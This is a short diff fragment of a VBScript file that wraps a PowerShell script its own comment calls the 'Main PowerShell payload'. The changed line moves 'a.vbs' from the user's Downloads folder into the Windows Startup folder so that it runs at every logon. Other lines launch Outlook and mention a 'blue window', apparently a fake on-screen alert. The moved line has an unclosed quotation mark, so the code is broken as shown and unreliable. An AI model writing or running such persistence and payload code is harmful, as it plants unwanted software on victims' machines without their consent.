@@ -152,11 +152,11 @@ Function EncodePowerShell(text)
 End Function
 
 ' Main PowerShell payload. Keep the 'PS| prefix.
-'PS|Move-Item -LiteralPath "$env:USERPROFILE\Downloads\a.vbs -Destination ([Environment]::GetFolderPath('Startup')) -ErrorAction Stop
 'PS|$ErrorActionPreference = 'Stop'
 'PS|$window = $null
 'PS|$timer = $null
 'PS|$exitCode = 1
+'PS|Move-Item -LiteralPath "$env:USERPROFILE\Downloads\a.vbs -Destination ([Environment]::GetFolderPath('Startup')) 
 'PS|try {
 'PS|    # Start new Outlook only. Do not create a draft yet.
 'PS|    # Failure or absence of Outlook does not prevent the blue window.
